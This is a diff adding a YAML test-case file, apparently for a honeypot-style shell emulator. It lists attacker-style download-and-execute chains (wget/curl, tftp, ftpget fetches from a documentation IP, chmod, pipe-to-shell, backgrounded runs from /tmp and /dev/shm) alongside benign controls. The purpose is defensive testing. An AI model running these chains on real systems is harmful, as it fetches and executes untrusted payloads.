@@ -1,0 +1,42 @@
+# Download, chmod, run: the chains that drop a payload. 198.51.100.23 serves files (the
+# reference container answers it, the emulator's fetch hook answers the same); .24 refuses;
+# .invalid does not resolve. Downloads in the emulator go through the fetch hook only.
+group: download_run
+cases:
+  - cd /tmp && wget http://198.51.100.23/x.sh && chmod +x x.sh && ./x.sh
+  - cd /tmp; wget -q http://198.51.100.23/x.sh -O a.sh; sh a.sh; rm -rf a.sh
+  - cd /tmp || cd /var/run || cd /mnt || cd /root || cd /; wget http://198.51.100.23/x.sh -q; curl -O http://198.51.100.23/y.sh -s; chmod 777 x.sh y.sh; sh x.sh; sh y.sh; rm -rf x.sh y.sh
+  - wget -qO- http://198.51.100.23/x.sh | sh
+  - curl -s http://198.51.100.23/x.sh | bash
+  - curl -fsSL http://198.51.100.23/x.sh | sh
+  - (curl -s http://198.51.100.23/x.sh || wget -qO- http://198.51.100.23/x.sh) | sh
+  - curl http://198.51.100.23/x.sh -o /tmp/.x && sh /tmp/.x
+  - curl -s -o /dev/null -w '%{http_code}\n' http://198.51.100.23/x.sh
+  - curl -sI http://198.51.100.23/x.sh | head -n 1
+  - curl -s http://198.51.100.23/nothing; echo $?
+  - curl -sf http://198.51.100.23/nothing; echo $?
+  - curl http://198.51.100.24/a.sh; echo $?
+  - curl http://nosuch.invalid/a.sh; echo $?
+  - wget http://198.51.100.24/a.sh; echo $?
+  - wget http://nosuch.invalid/a.sh; echo $?
+  - wget -q http://198.51.100.23/nothing; echo $?
+  - cd /tmp; wget http://198.51.100.23/bin/x86 2>/dev/null; ls -l x86; rm x86
+  - cd /tmp; wget http://198.51.100.23/x.sh 2>/dev/null; wget http://198.51.100.23/x.sh 2>/dev/null; ls
+  - cd /tmp; curl -sO http://198.51.100.23/x.sh; md5sum x.sh; sha256sum x.sh
+  - cd /dev/shm; wget -q http://198.51.100.23/x.sh; nohup sh x.sh >/dev/null 2>&1 & echo started
+  - cd /tmp; wget -q http://198.51.100.23/x.sh; setsid sh x.sh; echo $?
+  - cd /tmp && curl -s http://198.51.100.23/x.sh > s && chmod 700 s && ./s; echo "rc=$?"
+  - cd /tmp; for i in x86 arm mips; do wget -q http://198.51.100.23/bin/$i -O $i; chmod +x $i; done; ls
+  - tftp 198.51.100.23 -c get t.sh
+  - tftp -g -r t.sh 198.51.100.23
+  - ftpget -v -u anonymous -p anonymous 198.51.100.23 ftp.sh ftp.sh
+  - busybox wget http://198.51.100.23/x.sh -O /tmp/b.sh; echo $?; head -n 2 /tmp/b.sh
+  - scp root@198.51.100.23:/tmp/x /tmp/x
+  - python -c 'import urllib.request'
+  - python3 -c 'print(1)'
+  - perl -e 'print "ok\n"'
+  - apt-get install -y wget
+  - apt update
+  - yum install -y curl
+  - git clone http://198.51.100.23/repo.git
+  - gcc -o /tmp/a /tmp/a.c
